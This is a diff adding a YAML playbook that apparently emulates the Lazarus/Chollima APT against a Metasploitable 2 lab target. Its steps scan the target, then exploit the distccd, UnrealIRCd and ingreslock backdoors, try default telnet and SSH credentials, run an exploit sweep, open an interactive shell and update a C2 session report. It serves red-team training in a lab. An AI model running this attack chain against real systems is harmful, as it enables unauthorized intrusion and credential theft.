@@ -1,0 +1,88 @@
+name: apt_ms2_chollima
+version: 2
+description: 'Labyrinth Chollima (Lazarus Group, APT38, alias Hidden Cobra /
+  Velvet Chollima APT43) emulation on the Metasploitable 2 Linux gym: backdoor
+  service exploitation, distributed compiler abuse, legacy telnet shell and
+  credential harvesting.'
+enabled: true
+tags:
+- apt
+- chollima
+- apt38
+- apt43
+- metasploitable2
+- linux
+- gym
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: distcc
+  phase: initial_access
+  description: distccd compiler abuse for command execution (T1190 to T1059.004).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_distcc_exec --rhost
+    {target} --lhost {lhost} --lport {lport} --port 3632 --feed
+  timeout: 180
+  continue_on_error: true
+- id: unrealircd
+  phase: initial_access
+  description: UnrealIRCd backdoor exploitation (T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_unrealircd_backdoor
+    --rhost {target} --lhost {lhost} --lport {lport} --port 6667 --feed
+  timeout: 180
+  continue_on_error: true
+- id: ingreslock
+  phase: initial_access
+  description: Legacy ingreslock backdoor shell on port 1524 (T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_ingreslock --rhost
+    {target} --lhost {lhost} --lport {lport} --port 1524 --feed
+  timeout: 180
+  continue_on_error: true
+- id: telnet_creds
+  phase: credential_access
+  description: Telnet default credential access (T1078).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_telnet_default_creds
+    --rhost {target} --lhost {lhost} --lport {lport} --port 23 --feed
+  timeout: 180
+  continue_on_error: true
+- id: ssh_creds
+  phase: credential_access
+  description: SSH default credential access (T1110.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_ssh_default_creds --rhost
+    {target} --lhost {lhost} --lport {lport} --port 22 --feed
+  timeout: 180
+  continue_on_error: true
+- id: sweep
+  phase: execution
+  description: Full YAML exploit sweep from scan triggers.
+  run: atomic_exploit
+  timeout: 600
+  continue_on_error: true
+- id: shell
+  phase: postexp
+  description: Open the interactive shell through the exec-capable foothold.
+  run: atomic_shell --interactive {target}
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
